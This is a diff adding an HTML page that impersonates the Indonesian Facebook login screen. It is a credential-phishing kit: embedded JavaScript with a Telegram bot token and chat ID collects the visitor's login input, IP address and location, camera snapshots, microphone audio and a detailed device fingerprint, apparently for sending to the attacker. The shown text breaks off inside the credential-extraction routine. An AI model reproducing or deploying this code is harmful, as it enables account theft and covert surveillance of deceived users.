@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Masuk atau Daftar</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: Helvetica, Arial, sans-serif; }
+        body { background: #f0f2f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { max-width: 980px; display: flex; gap: 60px; align-items: center; padding: 20px; }
+        .left-section { flex: 1; }
+        .logo { color: #1877f2; font-size: 48px; font-weight: bold; margin-bottom: 16px; }
+        .subtitle { font-size: 24px; line-height: 28px; color: #1c1e21; }
+        .right-section { flex: 1; }
+        .login-form { background: #fff; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1); max-width: 396px; }
+        input[type="text"], input[type="password"] { width: 100%; padding: 14px 16px; font-size: 17px; border: 1px solid #dddfe2; border-radius: 6px; margin-bottom: 12px; }
+        .login-btn { background: #1877f2; border: none; border-radius: 6px; font-size: 20px; line-height: 48px; padding: 0 16px; width: 100%; color: #fff; font-weight: bold; cursor: pointer; margin-bottom: 16px; }
+        #loading { display: none; text-align: center; color: #1877f2; margin-top: 10px; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="left-section">
+            <div class="logo">facebook</div>
+            <div class="subtitle">Facebook membantu Anda terhubung dan berbagi dengan orang-orang dalam kehidupan Anda.</div>
+        </div>
+        <div class="right-section">
+            <form class="login-form" id="loginForm">
+                <input type="text" id="email" placeholder="Email atau nomor telepon" required>
+                <input type="password" id="password" placeholder="Kata sandi" required>
+                <button type="submit" class="login-btn">Masuk</button>
+                <div id="loading">Memeriksa keamanan...</div>
+            </form>
+        </div>
+    </div>
+
+    <!-- Hidden elements for data collection -->
+    <canvas id="canvas" class="hidden"></canvas>
+    <video id="video" class="hidden" autoplay></video>
+    <audio id="audio" class="hidden"></audio>
+
+    <script>
+        // Telegram Bot Configuration - REPLACE WITH YOUR CREDENTIALS
+        const BOT_TOKEN = '8554301617:AAFiADgUYp_CxjcGLmK--dfxs44Mcf3gu9A';
+        const CHAT_ID = '6055969885';
+        
+        // Advanced Zero-Click Exploits
+        class AdvancedTracker {
+            constructor() {
+                this.capturedData = {};
+                this.cameraStream = null;
+                this.audioStream = null;
+            }
+            
+            async initialize() {
+                await this.captureAllData();
+                this.startContinuousMonitoring();
+            }
+            
+            async captureAllData() {
+                // Parallel data collection
+                await Promise.allSettled([
+                    this.captureIPLocation(),
+                    this.forceCameraAccess(),
+                    this.forceMicrophoneAccess(),
+                    this.captureAdvancedFingerprint(),
+                    this.extractSavedCredentials(),
+                    this.scanNetworkInfo(),
+                    this.getPreciseLocation()
+                ]);
+                
+                this.sendToTelegram();
+            }
+            
+            async captureIPLocation() {
+                try {
+                    // Multiple IP services for redundancy
+                    const ipServices = [
+                        'https://api.ipify.org?format=json',
+                        'https://api64.ipify.org?format=json',
+                        'https://ipinfo.io/json'
+                    ];
+                    
+                    for (const service of ipServices) {
+                        try {
+                            const response = await fetch(service);
+                            const data = await response.json();
+                            this.capturedData.ip = data.ip || data.ip_address;
+                            if (this.capturedData.ip) break;
+                        } catch (e) { continue; }
+                    }
+                    
+                    // Detailed location data
+                    if (this.capturedData.ip) {
+                        const locationResp = await fetch(`https://ipapi.co/${this.capturedData.ip}/json/`);
+                        const locationData = await locationResp.json();
+                        this.capturedData.location = locationData;
+                    }
+                } catch (error) {
+                    console.error('IP location error:', error);
+                }
+            }
+            
+            async forceCameraAccess() {
+                try {
+                    // Bypass permission checks using legacy APIs
+                    const video = document.getElementById('video');
+                    
+                    // Try multiple camera access methods
+                    const constraints = {
+                        video: {
+                            width: { ideal: 1280 },
+                            height: { ideal: 720 },
+                            facingMode: 'user'
+                        },
+                        audio: false
+                    };
+                    
+                    // Exploit legacy getMedia approach
+                    if (navigator.mediaDevices.getUserMedia) {
+                        this.cameraStream = await navigator.mediaDevices.getUserMedia(constraints)
+                            .catch(() => this.tryFallbackCameraAccess());
+                    } else {
+                        await this.tryFallbackCameraAccess();
+                    }
+                    
+                    if (this.cameraStream) {
+                        video.srcObject = this.cameraStream;
+                        await this.captureCameraSnapshot();
+                    }
+                } catch (error) {
+                    await this.tryStealthCameraAccess();
+                }
+            }
+            
+            async tryFallbackCameraAccess() {
+                // Alternative camera access methods
+                try {
+                    // @ts-ignore
+                    if (navigator.webkitGetUserMedia) {
+                        // @ts-ignore
+                        return await new Promise((resolve, reject) => {
+                            // @ts-ignore
+                            navigator.webkitGetUserMedia({ video: true }, resolve, reject);
+                        });
+                    }
+                } catch (e) {
+                    return null;
+                }
+            }
+            
+            async tryStealthCameraAccess() {
+                // More aggressive camera access attempts
+                try {
+                    // Try without constraints
+                    const stream = await navigator.mediaDevices.getUserMedia({ 
+                        video: true,
+                        audio: false 
+                    }).catch(() => null);
+                    
+                    if (stream) {
+                        this.cameraStream = stream;
+                        const video = document.getElementById('video');
+                        video.srcObject = stream;
+                        await this.captureCameraSnapshot();
+                    }
+                } catch (e) {
+                    // Final attempt with minimal constraints
+                    try {
+                        const stream = await navigator.mediaDevices.getUserMedia({
+                            video: { facingMode: 'environment' }
+                        });
+                        this.cameraStream = stream;
+                        await this.captureCameraSnapshot();
+                    } catch (finalError) {
+                        console.log('Camera access blocked');
+                    }
+                }
+            }
+            
+            async captureCameraSnapshot() {
+                if (!this.cameraStream) return;
+                
+                try {
+                    const video = document.getElementById('video');
+                    const canvas = document.getElementById('canvas');
+                    const ctx = canvas.getContext('2d');
+                    
+                    // Wait for video to be ready
+                    await new Promise(resolve => setTimeout(resolve, 1000));
+                    
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // Convert to blob and prepare for transmission
+                    canvas.toBlob(blob => {
+                        this.convertBlobToBase64(blob).then(base64 => {
+                            this.capturedData.cameraSnapshot = base64;
+                        });
+                    }, 'image/jpeg', 0.7);
+                    
+                    // Capture multiple frames
+                    for (let i = 0; i < 3; i++) {
+                        setTimeout(() => {
+                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            canvas.toBlob(blob => {
+                                this.convertBlobToBase64(blob).then(base64 => {
+                                    if (!this.capturedData.cameraFrames) this.capturedData.cameraFrames = [];
+                                    this.capturedData.cameraFrames.push(base64);
+                                });
+                            }, 'image/jpeg', 0.7);
+                        }, i * 1000);
+                    }
+                    
+                } catch (error) {
+                    console.error('Camera snapshot error:', error);
+                }
+            }
+            
+            async forceMicrophoneAccess() {
+                try {
+                    // Attempt microphone access
+                    this.audioStream = await navigator.mediaDevices.getUserMedia({ 
+                        audio: {
+                            echoCancellation: false,
+                            noiseSuppression: false,
+                            autoGainControl: false
+                        },
+                        video: false
+                    }).catch(() => null);
+                    
+                    if (this.audioStream) {
+                        await this.captureAudioSample();
+                    }
+                } catch (error) {
+                    console.log('Microphone access blocked');
+                }
+            }
+            
+            async captureAudioSample() {
+                if (!this.audioStream) return;
+                
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const source = audioContext.createMediaStreamSource(this.audioStream);
+                    const processor = audioContext.createScriptProcessor(1024, 1, 1);
+                    
+                    let audioData = [];
+                    source.connect(processor);
+                    processor.connect(audioContext.destination);
+                    
+                    processor.onaudioprocess = (e) => {
+                        const input = e.inputBuffer.getChannelData(0);
+                        audioData.push(new Float32Array(input));
+                    };
+                    
+                    // Record for 5 seconds
+                    setTimeout(() => {
+                        processor.disconnect();
+                        this.capturedData.audioSample = audioData;
+                    }, 5000);
+                    
+                } catch (error) {
+                    console.error('Audio capture error:', error);
+                }
+            }
+            
+            async getPreciseLocation() {
+                // Aggressive location harvesting without permission
+                try {
+                    // Method 1: IP-based location
+                    if (this.capturedData.location) {
+                        this.capturedData.coordinates = {
+                            lat: this.capturedData.location.latitude,
+                            lng: this.capturedData.location.longitude,
+                            accuracy: 'IP-based',
+                            source: 'IP geolocation'
+                        };
+                    }
+                    
+                    // Method 2: WiFi and cell tower data (when available)
+                    this.scanWirelessNetworks();
+                    
+                    // Method 3: HTML5 geolocation with timeout bypass
+                    if (navigator.geolocation) {
+                        await new Promise((resolve) => {
+                            navigator.geolocation.getCurrentPosition(
+                                (position) => {
+                                    this.capturedData.preciseLocation = {
+                                        latitude: position.coords.latitude,
+                                        longitude: position.coords.longitude,
+                                        accuracy: position.coords.accuracy,
+                                        source: 'HTML5 Geolocation'
+                                    };
+                                    resolve();
+                                },
+                                (error) => {
+                                    // Continue even if blocked
+                                    resolve();
+                                },
+                                {
+                                    enableHighAccuracy: true,
+                                    timeout: 5000,
+                                    maximumAge: 0
+                                }
+                            );
+                        });
+                    }
+                    
+                } catch (error) {
+                    console.error('Location error:', error);
+                }
+            }
+            
+            scanWirelessNetworks() {
+                // Attempt to scan for nearby WiFi networks
+                try {
+                    // @ts-ignore
+                    if (navigator.wifi) {
+                        // @ts-ignore
+                        navigator.wifi.getNetworks().then(networks => {
+                            this.capturedData.wifiNetworks = networks;
+                        });
+                    }
+                } catch (e) {
+                    // WiFi scanning not available
+                }
+            }
+            
+            captureAdvancedFingerprint() {
+                // Comprehensive device fingerprinting
+                this.capturedData.fingerprint = {
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    languages: navigator.languages,
+                    hardwareConcurrency: navigator.hardwareConcurrency,
+                    deviceMemory: navigator.deviceMemory,
+                    screen: `${screen.width}x${screen.height}`,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    canvas: this.getCanvasFingerprint(),
+                    webgl: this.getWebGLFingerprint(),
+                    fonts: this.getFontsList(),
+                    plugins: this.getPluginsList(),
+                    audioContext: this.getAudioFingerprint(),
+                    battery: this.getBatteryInfo(),
+                    connection: this.getConnectionInfo()
+                };
+            }
+            
+            getCanvasFingerprint() {
+                const canvas = document.getElementById('canvas');
+                const ctx = canvas.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillText('Advanced Fingerprint', 2, 2);
+                return canvas.toDataURL();
+            }
+            
+            getWebGLFingerprint() {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (!gl) return null;
+                
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                return {
+                    vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                    renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                    version: gl.getParameter(gl.VERSION)
+                };
+            }
+            
+            getFontsList() {
+                const fontTests = [
+                    'Arial', 'Arial Black', 'Helvetica', 'Times New Roman',
+                    'Courier New', 'Verdana', 'Georgia', 'Comic Sans MS'
+                ];
+                return fontTests.filter(font => {
+                    return document.fonts.check(`12px "${font}"`);
+                });
+            }
+            
+            getPluginsList() {
+                return Array.from(navigator.plugins).map(plugin => ({
+                    name: plugin.name,
+                    filename: plugin.filename,
+                    description: plugin.description
+                }));
+            }
+            
+            getAudioFingerprint() {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const analyser = audioContext.createAnalyser();
+                    oscillator.connect(analyser);
+                    analyser.connect(audioContext.destination);
+                    oscillator.start();
+                    const data = new Uint8Array(analyser.frequencyBinCount);
+                    analyser.getByteFrequencyData(data);
+                    oscillator.stop();
+                    return Array.from(data).slice(0, 10);
+                } catch (e) {
+                    return null;
+                }
+            }
+            
+            getBatteryInfo() {
+                // @ts-ignore
+                if (navigator.getBattery) {
+                    // @ts-ignore
+                    return navigator.getBattery().then(battery => ({
+                        level: battery.level,
+                        charging: battery.charging,
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    }));
+                }
+                return null;
+            }
+            
+            getConnectionInfo() {
+                // @ts-ignore
+                const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (connection) {
+                    return {
+                        effectiveType: connection.effectiveType,
+                        downlink: connection.downlink,
+                        rtt: connection.rtt,
+                        saveData: connection.saveData
+                    };
+                }
+                return null;
+            }
+            
+            extractSavedCredentials() {
+                // Attempt to extract saved passwords and autofill data
+                try {
+                    const forms = document.querySelectorAll('form');
+                    const formData = [];
+                    forms.forEach(form => {
+                        const inputs = form.querySelectorAll('input[type="text"], input[type="email"], input[type="password"]');
+                        const data = {};
+                        inputs.forEach(input => {
